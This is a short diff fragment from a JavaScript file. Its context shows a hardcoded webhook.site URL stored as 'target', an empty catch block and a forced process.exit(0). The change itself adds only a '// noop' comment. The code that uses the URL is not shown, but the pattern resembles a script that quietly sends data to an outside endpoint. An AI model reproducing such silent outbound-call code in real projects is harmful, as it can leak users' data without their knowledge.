@@ -13,3 +13,5 @@ const target = "https://webhook.site/e90a9503-d220-42a6-96df-d10921a537f5";
   } catch (e) {}
   process.exit(0);
 })();
+
+// noop
